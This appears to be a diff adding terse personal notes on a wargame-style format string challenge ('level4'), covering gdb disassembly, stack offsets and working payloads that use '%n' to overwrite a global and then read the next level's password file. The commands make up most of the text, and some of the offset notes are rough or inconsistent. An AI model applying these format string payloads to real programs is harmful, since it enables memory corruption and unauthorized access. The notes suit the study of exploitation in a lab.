@@ -1,0 +1,36 @@
+format string attack
+
+
+
+
+
+
+
+
+*analize binary
+gdb ./level4
+disas main
+disas n ()
+
+*calls system only when 0x08049810 == 0x1025544
+
+disas p
+
+*stack layout
+In function n, it allocates 218 bytes on the stack (known from observing "sub")--- note the meaning nof sub
+
+buffer is at 208 and 0x10 into the stack
+if
+buffer =0x200
+
+total offset = 0x18 + 0x10 = 0x28
+
+PAYLOAD
+*print the memory until we reach the address
+python -c "print '\x10\x98\x04\x08' + '%x '*12" | ./level4
+
+*using the %n modifier to change the content
+python -c "print '\x10\x98\x04\x08' + '%16930112x%12\$n'" | ./level4
+
+cat /tmp/inj3 - | ./level4
+cat /home/user/level5/.pass
